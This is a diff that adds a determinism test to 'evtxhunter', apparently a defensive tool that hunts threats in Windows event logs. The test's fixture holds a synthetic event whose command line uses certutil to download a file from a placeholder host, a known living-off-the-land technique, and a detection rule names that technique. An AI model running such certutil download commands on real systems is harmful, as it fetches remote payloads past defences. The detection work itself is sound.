@@ -272,6 +272,31 @@ class Sysmon(unittest.TestCase):
                          ["lolbin-certutil-download"])
 
 
+class Deterministic(TempDir):
+    def test_output_does_not_depend_on_the_order_logs_are_named_in(self):
+        import io
+        from contextlib import redirect_stdout
+
+        from demo_story import build_story
+
+        from evtxhunter import cli
+        build_story(self.dir)
+        ev = Ev(5, T0, 4688, data={"CommandLine": "certutil -urlcache -f http://x/t", "SubjectUserName": "a"})
+        for name in ("A.evtx", "B.evtx"):                          # one finding folded across two logs
+            write_evtx(self.dir / name, [ev])
+        logs = sorted(str(p) for p in self.dir.glob("*.evtx"))
+
+        def run(paths):
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                cli.main(["--json", *paths])
+            return buf.getvalue()
+        first = run(logs)
+        self.assertEqual(first, run(logs))
+        self.assertEqual(first, run(list(reversed(logs))))
+        self.assertEqual(first, run([str(self.dir)]))
+
+
 class Damaged(TempDir):
     """A damaged log gives what can be read plus a named problem, never a silent clean result."""
 
